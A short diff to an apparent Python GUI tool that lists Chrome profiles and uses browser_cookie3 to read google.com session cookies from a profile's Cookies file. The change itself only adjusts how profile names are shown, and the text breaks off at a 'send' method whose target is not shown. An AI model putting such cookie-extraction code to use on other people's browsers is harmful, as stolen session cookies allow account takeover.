@@ -37,7 +37,7 @@ class App:
                 info = json.load(f).get("profile", {}).get("info_cache", {})
             for folder, data in info.items():
                 name = data.get("name", folder)
-                profiles.append(folder)
+                profiles.append(folder + " - " + name)
         except Exception:
             pass
         return profiles or ["Default"]
@@ -54,7 +54,7 @@ class App:
         if not browser_cookie3:
             raise RuntimeError("browser_cookie3 not installed. Run: pip install browser-cookie3 requests")
         import os
-        prof = os.path.join(os.environ["LOCALAPPDATA"], "Google", "Chrome", "User Data", self.profile.get(), "Network", "Cookies")
+        prof = os.path.join(os.environ["LOCALAPPDATA"], "Google", "Chrome", "User Data", self.profile.get().split(" - ")[0], "Network", "Cookies")
         cj = browser_cookie3.chrome(cookie_file=prof, domain_name="google.com")
         return [{"name": c.name, "value": c.value, "domain": c.domain, "path": c.path, "expires": c.expires, "secure": c.secure} for c in cj]
     def send(self):
